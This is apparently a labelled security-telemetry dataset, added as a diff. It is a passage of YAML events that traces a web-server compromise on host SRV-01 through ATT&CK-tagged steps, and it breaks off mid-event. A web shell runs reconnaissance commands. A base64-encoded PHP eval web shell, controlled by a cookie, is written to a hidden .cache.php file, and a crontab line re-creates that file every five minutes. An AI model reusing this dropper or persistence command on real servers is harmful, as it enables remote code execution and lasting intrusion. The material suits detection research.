+  parent:
+    image: /usr/sbin/php-fpm8.2
+    pid: 388219
+  process:
+    image: /bin/sh
+    pid: 600597
+    cmdline: sh -c "cat /etc/hosts"
+  attck:
+  - T1059.004
+  - T1505.003
+  - T1016
+  chain_step: 5
+- id: evt-1760
+  ts: '2026-10-21T13:54:40Z'
+  type: web_request
+  host: SRV-01
+  method: GET
+  url: /style.php
+  status_code: 200
+  user_agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:135.0) Gecko/20100101 Firefox/135.0
+  src:
+    ip: 194.165.16.77
+  bytes: 1004
+  attck:
+  - T1505.003
+  chain_step: 5
+- id: evt-1761
+  ts: '2026-10-21T13:54:41Z'
+  type: process_creation
+  host: SRV-01
+  user: www-data
+  parent:
+    image: /usr/sbin/php-fpm8.2
+    pid: 388226
+  process:
+    image: /bin/sh
+    pid: 600616
+    cmdline: sh -c "cat /etc/resolv.conf"
+  attck:
+  - T1059.004
+  - T1505.003
+  - T1016
+  chain_step: 5
+- id: evt-1765
+  ts: '2026-10-21T13:56:11Z'
+  type: web_request
+  host: SRV-01
+  method: GET
+  url: /style.php
+  status_code: 200
+  user_agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:135.0) Gecko/20100101 Firefox/135.0
+  src:
+    ip: 194.165.16.77
+  bytes: 422
+  attck:
+  - T1505.003
+  chain_step: 5
+- id: evt-1766
+  ts: '2026-10-21T13:56:12Z'
+  type: process_creation
+  host: SRV-01
+  user: www-data
+  parent:
+    image: /usr/sbin/php-fpm8.2
+    pid: 388211
+  process:
+    image: /bin/sh
+    pid: 600690
+    cmdline: sh -c "ps -ef"
+  attck:
+  - T1059.004
+  - T1505.003
+  - T1057
+  chain_step: 5
+- id: evt-1768
+  ts: '2026-10-21T13:57:03Z'
+  type: web_request
+  host: SRV-01
+  method: GET
+  url: /style.php
+  status_code: 200
+  user_agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:135.0) Gecko/20100101 Firefox/135.0
+  src:
+    ip: 194.165.16.77
+  bytes: 3086
+  attck:
+  - T1505.003
+  chain_step: 5
+- id: evt-1769
+  ts: '2026-10-21T13:57:04Z'
+  type: process_creation
+  host: SRV-01
+  user: www-data
+  parent:
+    image: /usr/sbin/php-fpm8.2
+    pid: 388211
+  process:
+    image: /bin/sh
+    pid: 600749
+    cmdline: sh -c "netstat -tenp"
+  attck:
+  - T1059.004
+  - T1505.003
+  - T1049
+  chain_step: 5
+- id: evt-1773
+  ts: '2026-10-21T13:57:29Z'
+  type: web_request
+  host: SRV-01
+  method: GET
+  url: /style.php
+  status_code: 200
+  user_agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:135.0) Gecko/20100101 Firefox/135.0
+  src:
+    ip: 194.165.16.77
+  bytes: 741
+  attck:
+  - T1505.003
+  chain_step: 5
+- id: evt-1774
+  ts: '2026-10-21T13:57:30Z'
+  type: process_creation
+  host: SRV-01
+  user: www-data
+  parent:
+    image: /usr/sbin/php-fpm8.2
+    pid: 388214
+  process:
+    image: /bin/sh
+    pid: 600746
+    cmdline: sh -c "ss -tunap"
+  attck:
+  - T1059.004
+  - T1505.003
+  - T1049
+  chain_step: 5
+- id: evt-1780
+  ts: '2026-10-21T13:59:45Z'
+  type: web_request
+  host: SRV-01
+  method: GET
+  url: /style.php
+  status_code: 200
+  user_agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:135.0) Gecko/20100101 Firefox/135.0
+  src:
+    ip: 194.165.16.77
+  bytes: 2215
+  attck:
+  - T1505.003
+  chain_step: 5
+- id: evt-1781
+  ts: '2026-10-21T13:59:46Z'
+  type: process_creation
+  host: SRV-01
+  user: www-data
+  parent:
+    image: /usr/sbin/php-fpm8.2
+    pid: 388230
+  process:
+    image: /bin/sh
+    pid: 600894
+    cmdline: sh -c "crontab -l"
+  attck:
+  - T1059.004
+  - T1505.003
+  chain_step: 5
+- id: evt-1783
+  ts: '2026-10-21T14:01:12Z'
+  type: web_request
+  host: SRV-01
+  method: GET
+  url: /style.php
+  status_code: 200
+  user_agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:135.0) Gecko/20100101 Firefox/135.0
+  src:
+    ip: 194.165.16.77
+  bytes: 2392
+  attck:
+  - T1505.003
+  chain_step: 5
+- id: evt-1784
+  ts: '2026-10-21T14:01:13Z'
+  type: process_creation
+  host: SRV-01
+  user: www-data
+  parent:
+    image: /usr/sbin/php-fpm8.2
+    pid: 388211
+  process:
+    image: /bin/sh
+    pid: 600948
+    cmdline: sh -c "last -n 30"
+  attck:
+  - T1059.004
+  - T1505.003
+  - T1033
+  chain_step: 5
+- id: evt-1785
+  ts: '2026-10-21T14:02:40Z'
+  type: web_request
+  host: SRV-01
+  method: GET
+  url: /style.php
+  status_code: 200
+  user_agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:135.0) Gecko/20100101 Firefox/135.0
+  src:
+    ip: 194.165.16.77
+  bytes: 4066
+  attck:
+  - T1505.003
+  chain_step: 5
+- id: evt-1786
+  ts: '2026-10-21T14:02:41Z'
+  type: process_creation
+  host: SRV-01
+  user: www-data
+  parent:
+    image: /usr/sbin/php-fpm8.2
+    pid: 388211
+  process:
+    image: /bin/sh
+    pid: 601064
+    cmdline: sh -c "df -a"
+  attck:
+  - T1059.004
+  - T1505.003
+  - T1082
+  chain_step: 5
+- id: evt-1849
+  ts: '2026-10-21T16:29:57Z'
+  type: web_request
+  host: SRV-01
+  method: GET
+  url: /wp-22.php
+  status_code: 200
+  user_agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:135.0) Gecko/20100101 Firefox/135.0
+  src:
+    ip: 5.181.86.203
+  bytes: 1290
+  attck:
+  - T1505.003
+  chain_step: 6
+- id: evt-1851
+  ts: '2026-10-21T16:31:20Z'
+  type: web_request
+  host: SRV-01
+  method: GET
+  url: /style.php
+  status_code: 200
+  user_agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:135.0) Gecko/20100101 Firefox/135.0
+  src:
+    ip: 5.181.86.203
+  bytes: 0
+  attck:
+  - T1505.003
+  chain_step: 6
+- id: evt-1852
+  ts: '2026-10-21T16:31:21Z'
+  type: process_creation
+  host: SRV-01
+  user: www-data
+  parent:
+    image: /bin/sh
+    pid: 609059
+  process:
+    image: /usr/bin/base64
+    pid: 609089
+    cmdline: base64 -d
+  attck:
+  - T1140
+  chain_step: 6
+- id: evt-1853
+  ts: '2026-10-21T16:31:21Z'
+  type: file_create
+  host: SRV-01
+  user: www-data
+  process:
+    image: /usr/bin/base64
+    pid: 609089
+  file:
+    path: /var/www/craft/web/assets/.cache.php
+    name: .cache.php
+  hashes:
+    sha256: c3aad042ff0ee48966dbdd1dd8073831cd45e7e1c7af4d3ae4711f151fd828c6
+  attck:
+  - T1505.003
+  - T1027
+  - T1140
+  chain_step: 6
+- id: evt-1854
+  ts: '2026-10-21T16:31:21Z'
+  type: process_creation
+  host: SRV-01
+  user: www-data
+  parent:
+    image: /usr/sbin/php-fpm8.2
+    pid: 388211
+  process:
+    image: /bin/sh
+    pid: 609059
+    cmdline: sh -c "echo PD9waHAgQGV2YWwoYmFzZTY0X2RlY29kZSgkX0NPT0tJRVsiZCJdKSk7ID8+ | base64 -d > /var/www/craft/web/assets/.cache.php"
+  attck:
+  - T1059.004
+  - T1027
+  - T1140
+  chain_step: 6
+- id: evt-1855
+  ts: '2026-10-21T16:32:05Z'
+  type: web_request
+  host: SRV-01
+  method: GET
+  url: /style.php
+  status_code: 200
+  user_agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:135.0) Gecko/20100101 Firefox/135.0
+  src:
+    ip: 5.181.86.203
+  bytes: 0
+  attck:
+  - T1505.003
+  chain_step: 6
+- id: evt-1856
+  ts: '2026-10-21T16:32:06Z'
+  type: process_creation
+  host: SRV-01
+  user: www-data
+  parent:
+    image: /usr/sbin/php-fpm8.2
+    pid: 388226
+  process:
+    image: /bin/sh
+    pid: 609098
+    cmdline: sh -c "chmod 444 /var/www/craft/web/assets/.cache.php"
+  attck:
+  - T1059.004
+  - T1222.002
+  chain_step: 6
+- id: evt-1861
+  ts: '2026-10-21T16:33:48Z'
+  type: web_request
+  host: SRV-01
+  method: GET
+  url: /style.php
+  status_code: 200
+  user_agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:135.0) Gecko/20100101 Firefox/135.0
+  src:
+    ip: 5.181.86.203
+  bytes: 0
+  attck:
+  - T1505.003
+  chain_step: 6
+- id: evt-1862
+  ts: '2026-10-21T16:33:49Z'
+  type: process_creation
+  host: SRV-01
+  user: www-data
+  parent:
+    image: /usr/sbin/php-fpm8.2
+    pid: 388214
+  process:
+    image: /bin/sh
+    pid: 609203
+    cmdline: sh -c "(crontab -l; echo '*/5 * * * * [ -f /var/www/craft/web/assets/.cache.php ] || echo PD9waHAgQGV2YWwoYmFzZTY0X2RlY29kZSgkX0NPT0tJRVsiZCJdKSk7ID8+ | base64 -d > /var/www/craft/web/assets/.cache.php') | crontab -"
+  attck:
+  - T1059.004
+  - T1053.003
+  chain_step: 6
+- id: evt-1863
+  ts: '2026-10-21T16:33:49Z'
+  type: process_creation
+  host: SRV-01
+  user: www-data
+  parent:
+    image: /bin/sh
+    pid: 609203
+  process:
+    image: /usr/bin/crontab
+    pid: 609213
+    cmdline: crontab -l
+  attck:
+  - T1053.003
+  chain_step: 6
+- id: evt-1864
+  ts: '2026-10-21T16:33:49Z'
+  type: process_creation
+  host: SRV-01
+  user: www-data
+  parent:
+    image: /bin/sh
+    pid: 609203
+  process:
+    image: /usr/bin/crontab
+    pid: 609217
+    cmdline: crontab -
+  attck:
+  - T1053.003
+  chain_step: 6
+- id: evt-1865
+  ts: '2026-10-21T16:33:50Z'
+  type: file_create
+  host: SRV-01
+  user: www-data
+  process:
+    image: /usr/bin/crontab
+    pid: 609217
+  file:
+    path: /var/spool/cron/crontabs/www-data
+    name: www-data
+  hashes:
+    sha256: 6bf60b0e18d94d292720df40d6ba4a5606f98959338443e8506a081eb69a80b3
+  attck:
+  - T1053.003
+  chain_step: 6
+- id: evt-1867
+  ts: '2026-10-21T16:35:00Z'
+  type: process_creation
+  host: SRV-01
+  user: www-data
+  parent:
+    image: /usr/sbin/cron
+    pid: 611
+  process:
+    image: /bin/sh
+    pid: 609273
+    cmdline: sh -c "[ -f /var/www/craft/web/assets/.cache.php ] || echo PD9waHAgQGV2YWwoYmFzZTY0X2RlY29kZSgkX0NPT0tJRVsiZCJdKSk7ID8+ | base64 -d > /var/www/craft/web/assets/.cache.php"
+  attck:
+  - T1053.003
+  chain_step: 7
+- id: evt-1869
+  ts: '2026-10-21T16:40:01Z'
+  type: process_creation
+  host: SRV-01
+  user: www-data
+  parent:
+    image: /usr/sbin/cron
+    pid: 611
+  process:
+    image: /bin/sh
+    pid: 609545
+    cmdline: sh -c "[ -f /var/www/craft/web/assets/.cache.php ] || echo PD9waHAgQGV2YWwoYmFzZTY0X2RlY29kZSgkX0NPT0tJRVsiZCJdKSk7ID8+ | base64 -d > /var/www/craft/web/assets/.cache.php"
+  attck:
+  - T1053.003
+  chain_step: 7
+- id: evt-1875
+  ts: '2026-10-21T16:45:01Z'
+  type: process_creation
+  host: SRV-01
+  user: www-data
+  parent:
+    image: /usr/sbin/cron
+    pid: 611
+  process:
+    image: /bin/sh
+    pid: 609824
+    cmdline: sh -c "[ -f /var/www/craft/web/assets/.cache.php ] || echo PD9waHAgQGV2YWwoYmFzZTY0X2RlY29kZSgkX0NPT0tJRVsiZCJdKSk7ID8+ | base64 -d > /var/www/craft/web/assets/.cache.php"
+  attck:
+  - T1053.003
+  chain_step: 7
+- id: evt-1876
+  ts: '2026-10-21T16:50:00Z'
+  type: process_creation
+  host: SRV-01
+  user: www-data
+  parent:
+    image: /usr/sbin/cron
+    pid: 611
+  process:
+    image: /bin/sh
+    pid: 610083
+    cmdline: sh -c "[ -f /var/www/craft/web/assets/.cache.php ] || echo PD9waHAgQGV2YWwoYmFzZTY0X2RlY29kZSgkX0NPT0tJRVsiZCJdKSk7ID8+ | base64 -d > /var/www/craft/web/assets/.cache.php"
+  attck:
+  - T1053.003
+  chain_step: 7
+- id: evt-1878
+  ts: '2026-10-21T16:55:00Z'
+  type: process_creation
+  host: SRV-01
+  user: www-data
+  parent:
+    image: /usr/sbin/cron
+    pid: 611
+  process:
+    image: /bin/sh
+    pid: 610338
+    cmdline: sh -c "[ -f /var/www/craft/web/assets/.cache.php ] || echo PD9waHAgQGV2YWwoYmFzZTY0X2RlY29kZSgkX0NPT0tJRVsiZCJdKSk7ID8+ | base64 -d > /var/www/craft/web/assets/.cache.php"
+  attck:
+  - T1053.003
+  chain_step: 7
+- id: evt-1879
+  ts: '2026-10-21T17:00:00Z'
+  type: process_creation
+  host: SRV-01
+  user: www-data
+  parent:
+    image: /usr/sbin/cron
+    pid: 611
+  process:
+    image: /bin/sh
+    pid: 610633
+    cmdline: sh -c "[ -f /var/www/craft/web/assets/.cache.php ] || echo PD9waHAgQGV2YWwoYmFzZTY0X2RlY29kZSgkX0NPT0tJRVsiZCJdKSk7ID8+ | base64 -d > /var/www/craft/web/assets/.cache.php"
+  attck:
+  - T1053.003
+  chain_step: 7
+- id: evt-1881
+  ts: '2026-10-21T17:05:00Z'
+  type: process_creation
+  host: SRV-01
+  user: www-data
+  parent:
+    image: /usr/sbin/cron
+    pid: 611
+  process:
+    image: /bin/sh
+    pid: 610898
+    cmdline: sh -c "[ -f /var/www/craft/web/assets/.cache.php ] || echo PD9waHAgQGV2YWwoYmFzZTY0X2RlY29kZSgkX0NPT0tJRVsiZCJdKSk7ID8+ | base64 -d > /var/www/craft/web/assets/.cache.php"
+  attck:
+  - T1053.003
+  chain_step: 7
+- id: evt-1883
+  ts: '2026-10-21T17:10:01Z'
+  type: process_creation
+  host: SRV-01
+  user: www-data
+  parent:
+    image: /usr/sbin/cron
+    pid: 611
+  process:
+    image: /bin/sh
+    pid: 611154
+    cmdline: sh -c "[ -f /var/www/craft/web/assets/.cache.php ] || echo PD9waHAgQGV2YWwoYmFzZTY0X2RlY29kZSgkX0NPT0tJRVsiZCJdKSk7ID8+ | base64 -d > /var/www/craft/web/assets/.cache.php"
+  attck:
+  - T1053.003
+  chain_step: 7
+- id: evt-1885
+  ts: '2026-10-21T17:15:01Z'
+  type: process_creation
+  host: SRV-01
+  user: www-data
+  parent:
+    image: /usr/sbin/cron
+    pid: 611
+  process:
+    image: /bin/sh
+    pid: 611434
+    cmdline: sh -c "[ -f /var/www/craft/web/assets/.cache.php ] || echo PD9waHAgQGV2YWwoYmFzZTY0X2RlY29kZSgkX0NPT0tJRVsiZCJdKSk7ID8+ | base64 -d > /var/www/craft/web/assets/.cache.php"
+  attck:
+  - T1053.003
+  chain_step: 7
+- id: evt-1892
+  ts: '2026-10-21T17:20:01Z'
+  type: process_creation
+  host: SRV-01
+  user: www-data
+  parent:
+    image: /usr/sbin/cron
+    pid: 611
+  process:
+    image: /bin/sh
+    pid: 611713
+    cmdline: sh -c "[ -f /var/www/craft/web/assets/.cache.php ] || echo PD9waHAgQGV2YWwoYmFzZTY0X2RlY29kZSgkX0NPT0tJRVsiZCJdKSk7ID8+ | base64 -d > /var/www/craft/web/assets/.cache.php"
+  attck:
+  - T1053.003
+  chain_step: 7
+- id: evt-1895
+  ts: '2026-10-21T17:25:00Z'
+  type: process_creation
+  host: SRV-01
+  user: www-data
+  parent:
+    image: /usr/sbin/cron
+    pid: 611
+  process:
+    image: /bin/sh
+    pid: 611983
+    cmdline: sh -c "[ -f /var/www/craft/web/assets/.cache.php ] || echo PD9waHAgQGV2YWwoYmFzZTY0X2RlY29kZSgkX0NPT0tJRVsiZCJdKSk7ID8+ | base64 -d > /var/www/craft/web/assets/.cache.php"
+  attck:
+  - T1053.003
+  chain_step: 7
+- id: evt-1904
+  ts: '2026-10-21T17:30:00Z'
+  type: process_creation
+  host: SRV-01
+  user: www-data
+  parent:
+    image: /usr/sbin/cron
+    pid: 611
+  process:
+    image: /bin/sh
+    pid: 612237
+    cmdline: sh -c "[ -f /var/www/craft/web/assets/.cache.php ] || echo PD9waHAgQGV2YWwoYmFzZTY0X2RlY29kZSgkX0NPT0tJRVsiZCJdKSk7ID8+ | base64 -d > /var/www/craft/web/assets/.cache.php"
+  attck:
+  - T1053.003
+  chain_step: 7
+- id: evt-1906
+  ts: '2026-10-21T17:35:00Z'
+  type: process_creation
+  host: SRV-01
+  user: www-data
+  parent:
+    image: /usr/sbin/cron
+    pid: 611
+  process:
+    image: /bin/sh
+    pid: 612512
+    cmdline: sh -c "[ -f /var/www/craft/web/assets/.cache.php ] || echo PD9waHAgQGV2YWwoYmFzZTY0X2RlY29kZSgkX0NPT0tJRVsiZCJdKSk7ID8+ | base64 -d > /var/www/craft/web/assets/.cache.php"
+  attck:
+  - T1053.003
+  chain_step: 7
+- id: evt-1911
+  ts: '2026-10-21T17:40:00Z'
+  type: process_creation
+  host: SRV-01
+  user: www-data
+  parent:
+    image: /usr/sbin/cron
+    pid: 611
+  process:
+    image: /bin/sh
+    pid: 612788
+    cmdline: sh -c "[ -f /var/www/craft/web/assets/.cache.php ] || echo PD9waHAgQGV2YWwoYmFzZTY0X2RlY29kZSgkX0NPT0tJRVsiZCJdKSk7ID8+ | base64 -d > /var/www/craft/web/assets/.cache.php"
+  attck:
+  - T1053.003
+  chain_step: 7
+- id: evt-1914
+  ts: '2026-10-21T17:45:00Z'
+  type: process_creation
+  host: SRV-01
+  user: www-data
+  parent:
+    image: /usr/sbin/cron
+    pid: 611
+  process:
+    image: /bin/sh
+    pid: 613044
+    cmdline: sh -c "[ -f /var/www/craft/web/assets/.cache.php ] || echo PD9waHAgQGV2YWwoYmFzZTY0X2RlY29kZSgkX0NPT0tJRVsiZCJdKSk7ID8+ | base64 -d > /var/www/craft/web/assets/.cache.php"
+  attck:
+  - T1053.003
+  chain_step: 7
+- id: evt-1916
+  ts: '2026-10-21T17:50:01Z'
+  type: process_creation
+  host: SRV-01
+  user: www-data
+  parent:
+    image: /usr/sbin/cron
+    pid: 611
+  process:
+    image: /bin/sh
+    pid: 613316
+    cmdline: sh -c "[ -f /var/www/craft/web/assets/.cache.php ] || echo PD9waHAgQGV2YWwoYmFzZTY0X2RlY29kZSgkX0NPT0tJRVsiZCJdKSk7ID8+ | base64 -d > /var/www/craft/web/assets/.cache.php"
+  attck:
+  - T1053.003
+  chain_step: 7
+- id: evt-1917
+  ts: '2026-10-21T17:55:00Z'
+  type: process_creation
+  host: SRV-01
+  user: www-data
+  parent:
+    image: /usr/sbin/cron
+    pid: 611
+  process:
+    image: /bin/sh
+    pid: 613608
+    cmdline: sh -c "[ -f /var/www/craft/web/assets/.cache.php ] || echo PD9waHAgQGV2YWwoYmFzZTY0X2RlY29kZSgkX0NPT0tJRVsiZCJdKSk7ID8+ | base64 -d > /var/www/craft/web/assets/.cache.php"
+  attck:
+  - T1053.003
+  chain_step: 7
+- id: evt-1918
+  ts: '2026-10-21T18:00:00Z'
+  type: process_creation
+  host: SRV-01
+  user: www-data
+  parent:
+    image: /usr/sbin/cron
+    pid: 611
+  process:
+    image: /bin/sh
+    pid: 613872
+    cmdline: sh -c "[ -f /var/www/craft/web/assets/.cache.php ] || echo PD9waHAgQGV2YWwoYmFzZTY0X2RlY29kZSgkX0NPT0tJRVsiZCJdKSk7ID8+ | base64 -d > /var/www/craft/web/assets/.cache.php"
+  attck:
+  - T1053.003
+  chain_step: 7
+- id: evt-1920
+  ts: '2026-10-21T18:05:01Z'
+  type: process_creation
+  host: SRV-01
+  user: www-data
+  parent:
+    image: /usr/sbin/cron
+    pid: 611
+  process:
+    image: /bin/sh
+    pid: 614143
+    cmdline: sh -c "[ -f /var/www/craft/web/assets/.cache.php ] || echo PD9waHAgQGV2YWwoYmFzZTY0X2RlY29kZSgkX0NPT0tJRVsiZCJdKSk7ID8+ | base64 -d > /var/www/craft/web/assets/.cache.php"
+  attck:
+  - T1053.003
+  chain_step: 7
+- id: evt-1922
+  ts: '2026-10-21T18:10:01Z'
+  type: process_creation
+  host: SRV-01
+  user: www-data
+  parent:
+    image: /usr/sbin/cron
+    pid: 611
+  process:
+    image: /bin/sh
+    pid: 614391
+    cmdline: sh -c "[ -f /var/www/craft/web/assets/.cache.php ] || echo PD9waHAgQGV2YWwoYmFzZTY0X2RlY29kZSgkX0NPT0tJRVsiZCJdKSk7ID8+ | base64 -d > /var/www/craft/web/assets/.cache.php"
+  attck:
+  - T1053.003
+  chain_step: 7
+- id: evt-1923
+  ts: '2026-10-21T18:15:01Z'
+  type: process_creation
+  host: SRV-01
+  user: www-data
+  parent:
+    image: /usr/sbin/cron
+    pid: 611
+  process:
+    image: /bin/sh
+    pid: 614684
+    cmdline: sh -c "[ -f /var/www/craft/web/assets/.cache.php ] || echo PD9waHAgQGV2YWwoYmFzZTY0X2RlY29kZSgkX0NPT0tJRVsiZCJdKSk7ID8+ | base64 -d > /var/www/craft/web/assets/.cache.php"
+  attck:
+  - T1053.003
+  chain_step: 7
+- id: evt-1924
+  ts: '2026-10-21T18:20:00Z'
+  type: process_creation
+  host: SRV-01
+  user: www-data
+  parent:
+    image: /usr/sbin/cron
+    pid: 611
+  process:
+    image: /bin/sh
+    pid: 614957
+    cmdline: sh -c "[ -f /var/www/craft/web/assets/.cache.php ] || echo PD9waHAgQGV2YWwoYmFzZTY0X2RlY29kZSgkX0NPT0tJRVsiZCJdKSk7ID8+ | base64 -d > /var/www/craft/web/assets/.cache.php"
+  attck:
+  - T1053.003
+  chain_step: 7
+- id: evt-1926
+  ts: '2026-10-21T18:25:01Z'
+  type: process_creation
+  host: SRV-01
+  user: www-data
+  parent:
+    image: /usr/sbin/cron
+    pid: 611
+  process:
+    image: /bin/sh
+    pid: 615208
+    cmdline: sh -c "[ -f /var/www/craft/web/assets/.cache.php ] || echo PD9waHAgQGV2YWwoYmFzZTY0X2RlY29kZSgkX0NPT0tJRVsiZCJdKSk7ID8+ | base64 -d > /var/www/craft/web/assets/.cache.php"
+  attck:
+  - T1053.003
+  chain_step: 7
+- id: evt-1927
+  ts: '2026-10-21T18:30:00Z'
+  type: process_creation
+  host: SRV-01
+  user: www-data
+  parent:
+    image: /usr/sbin/cron
+    pid: 611
+  process:
+    image: /bin/sh
+    pid: 615483
+    cmdline: sh -c "[ -f /var/www/craft/web/assets/.cache.php ] || echo PD9waHAgQGV2YWwoYmFzZTY0X2RlY29kZSgkX0NPT0tJRVsiZCJdKSk7ID8+ | base64 -d > /var/www/craft/web/assets/.cache.php"
+  attck:
+  - T1053.003
+  chain_step: 7
+- id: evt-1929
+  ts: '2026-10-21T18:35:01Z'
+  type: process_creation
+  host: SRV-01
+  user: www-data
+  parent:
+    image: /usr/sbin/cron
+    pid: 611
+  process:
+    image: /bin/sh
+    pid: 615734
+    cmdline: sh -c "[ -f /var/www/craft/web/assets/.cache.php ] || echo PD9waHAgQGV2YWwoYmFzZTY0X2RlY29kZSgkX0NPT0tJRVsiZCJdKSk7ID8+ | base64 -d > /var/www/craft/web/assets/.cache.php"
+  attck:
+  - T1053.003
+  chain_step: 7
+- id: evt-1933
+  ts: '2026-10-21T18:40:01Z'
+  type: process_creation
+  host: SRV-01
+  user: www-data
+  parent:
+    image: /usr/sbin/cron
+    pid: 611
+  process:
+    image: /bin/sh
+    pid: 616035
+    cmdline: sh -c "[ -f /var/www/craft/web/assets/.cache.php ] || echo PD9waHAgQGV2YWwoYmFzZTY0X2RlY29kZSgkX0NPT0tJRVsiZCJdKSk7ID8+ | base64 -d > /var/www/craft/web/assets/.cache.php"
+  attck:
+  - T1053.003
+  chain_step: 7
+- id: evt-1935
+  ts: '2026-10-21T18:45:00Z'
+  type: process_creation
+  host: SRV-01
+  user: www-data
+  parent:
+    image: /usr/sbin/cron
+    pid: 611
+  process:
+    image: /bin/sh
+    pid: 616292
+    cmdline: sh -c "[ -f /var/www/craft/web/assets/.cache.php ] || echo PD9waHAgQGV2YWwoYmFzZTY0X2RlY29kZSgkX0NPT0tJRVsiZCJdKSk7ID8+ | base64 -d > /var/www/craft/web/assets/.cache.php"
+  attck:
+  - T1053.003
+  chain_step: 7
+- id: evt-1937
+  ts: '2026-10-21T18:50:01Z'
+  type: process_creation
+  host: SRV-01
+  user: www-data
+  parent:
+    image: /usr/sbin/cron
+    pid: 611
+  process:
+    image: /bin/sh
+    pid: 616546
+    cmdline: sh -c "[ -f /var/www/craft/web/assets/.cache.php ] || echo PD9waHAgQGV2YWwoYmFzZTY0X2RlY29kZSgkX0NPT0tJRVsiZCJdKSk7ID8+ | base64 -d > /var/www/craft/web/assets/.cache.php"
+  attck:
+  - T1053.003
+  chain_step: 7
+- id: evt-1938
+  ts: '2026-10-21T18:55:00Z'
+  type: process_creation
+  host: SRV-01
+  user: www-data
+  parent:
+    image: /usr/sbin/cron
+    pid: 611
+  process:
+    image: /bin/sh
+    pid: 616843
+    cmdline: sh -c "[ -f /var/www/craft/web/assets/.cache.php ] || echo PD9waHAgQGV2YWwoYmFzZTY0X2RlY29kZSgkX0NPT0tJRVsiZCJdKSk7ID8+ | base64 -d > /var/www/craft/web/assets/.cache.php"
+  attck:
+  - T1053.003
+  chain_step: 7
+- id: evt-1939
+  ts: '2026-10-21T19:00:00Z'
+  type: process_creation
+  host: SRV-01
+  user: www-data
+  parent:
+    image: /usr/sbin/cron
+    pid: 611
+  process:
+    image: /bin/sh
+    pid: 617097
+    cmdline: sh -c "[ -f /var/www/craft/web/assets/.cache.php ] || echo PD9waHAgQGV2YWwoYmFzZTY0X2RlY29kZSgkX0NPT0tJRVsiZCJdKSk7ID8+ | base64 -d > /var/www/craft/web/assets/.cache.php"
+  attck:
+  - T1053.003
+  chain_step: 7
+- id: evt-1941
+  ts: '2026-10-21T19:05:01Z'
+  type: process_creation
+  host: SRV-01
+  user: www-data
+  parent:
+    image: /usr/sbin/cron
+    pid: 611
+  process:
+    image: /bin/sh
+    pid: 617366
+    cmdline: sh -c "[ -f /var/www/craft/web/assets/.cache.php ] || echo PD9waHAgQGV2YWwoYmFzZTY0X2RlY29kZSgkX0NPT0tJRVsiZCJdKSk7ID8+ | base64 -d > /var/www/craft/web/assets/.cache.php"
+  attck:
+  - T1053.003
+  chain_step: 7
+- id: evt-1942
+  ts: '2026-10-21T19:10:01Z'
+  type: process_creation
+  host: SRV-01
+  user: www-data
+  parent:
+    image: /usr/sbin/cron
+    pid: 611
+  process:
+    image: /bin/sh
+    pid: 617639
+    cmdline: sh -c "[ -f /var/www/craft/web/assets/.cache.php ] || echo PD9waHAgQGV2YWwoYmFzZTY0X2RlY29kZSgkX0NPT0tJRVsiZCJdKSk7ID8+ | base64 -d > /var/www/craft/web/assets/.cache.php"
+  attck:
+  - T1053.003
+  chain_step: 7
+- id: evt-1946
+  ts: '2026-10-21T19:15:00Z'
+  type: process_creation
+  host: SRV-01
+  user: www-data
+  parent:
+    image: /usr/sbin/cron
+    pid: 611
+  process:
+    image: /bin/sh
+    pid: 617906
+    cmdline: sh -c "[ -f /var/www/craft/web/assets/.cache.php ] || echo PD9waHAgQGV2YWwoYmFzZTY0X2RlY29kZSgkX0NPT0tJRVsiZCJdKSk7ID8+ | base64 -d > /var/www/craft/web/assets/.cache.php"
+  attck:
+  - T1053.003
+  chain_step: 7
+- id: evt-1948
+  ts: '2026-10-21T19:20:01Z'
+  type: process_creation
+  host: SRV-01
+  user: www-data
+  parent:
+    image: /usr/sbin/cron
+    pid: 611
+  process:
+    image: /bin/sh
+    pid: 618195
+    cmdline: sh -c "[ -f /var/www/craft/web/assets/.cache.php ] || echo PD9waHAgQGV2YWwoYmFzZTY0X2RlY29kZSgkX0NPT0tJRVsiZCJdKSk7ID8+ | base64 -d > /var/www/craft/web/assets/.cache.php"
+  attck:
+  - T1053.003
+  chain_step: 7
+- id: evt-1953
+  ts: '2026-10-21T19:25:00Z'
+  type: process_creation
+  host: SRV-01
+  user: www-data
+  parent:
+    image: /usr/sbin/cron
+    pid: 611
+  process:
+    image: /bin/sh
+    pid: 618468
+    cmdline: sh -c "[ -f /var/www/craft/web/assets/.cache.php ] || echo PD9waHAgQGV2YWwoYmFzZTY0X2RlY29kZSgkX0NPT0tJRVsiZCJdKSk7ID8+ | base64 -d > /var/www/craft/web/assets/.cache.php"
+  attck:
+  - T1053.003
+  chain_step: 7
+- id: evt-1954
+  ts: '2026-10-21T19:30:00Z'
+  type: process_creation
+  host: SRV-01
+  user: www-data
+  parent:
+    image: /usr/sbin/cron
+    pid: 611
+  process:
+    image: /bin/sh
+    pid: 618729
+    cmdline: sh -c "[ -f /var/www/craft/web/assets/.cache.php ] || echo PD9waHAgQGV2YWwoYmFzZTY0X2RlY29kZSgkX0NPT0tJRVsiZCJdKSk7ID8+ | base64 -d > /var/www/craft/web/assets/.cache.php"
+  attck:
+  - T1053.003
+  chain_step: 7
+- id: evt-1956
+  ts: '2026-10-21T19:35:01Z'
+  type: process_creation
+  host: SRV-01
+  user: www-data
+  parent:
+    image: /usr/sbin/cron
+    pid: 611
+  process:
+    image: /bin/sh
+    pid: 618981
+    cmdline: sh -c "[ -f /var/www/craft/web/assets/.cache.php ] || echo PD9waHAgQGV2YWwoYmFzZTY0X2RlY29kZSgkX0NPT0tJRVsiZCJdKSk7ID8+ | base64 -d > /var/www/craft/web/assets/.cache.php"
+  attck:
+  - T1053.003
+  chain_step: 7
+- id: evt-1958
+  ts: '2026-10-21T19:40:01Z'
+  type: process_creation
+  host: SRV-01
+  user: www-data
+  parent:
+    image: /usr/sbin/cron
+    pid: 611
+  process:
+    image: /bin/sh
+    pid: 619243
